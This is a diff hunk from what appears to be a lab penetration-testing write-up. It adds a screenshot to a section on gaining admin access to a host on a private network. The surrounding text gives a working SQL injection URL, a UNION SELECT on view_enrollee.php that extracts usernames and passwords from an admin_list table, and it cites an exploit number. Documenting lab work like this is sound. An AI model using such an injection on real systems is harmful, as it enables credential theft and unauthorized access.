@@ -33,6 +33,9 @@ This got me into the system but I still didn't have the root password
 
 ### How you achieved root/Administrative level compromise
 Exploit 50398 should give out the admin password
+![image](https://github.com/user-attachments/assets/496c6a3f-50c9-4b2c-b062-e0962210f8ff)
+
+
 Using the SQL injection `https://10.0.5.31/entrance_exam/admin/view_enrollee.php?id=1'+UNION+SELECT+1,2,3,4,5,6,password,username,9,10,11,12,13,14,15+FROM+admin_list;` displayed the admin password
 ![Screenshot 2024-10-31 000123](https://github.com/user-attachments/assets/1938584e-8b70-49fc-a87a-f3b2dda77dcc)
 
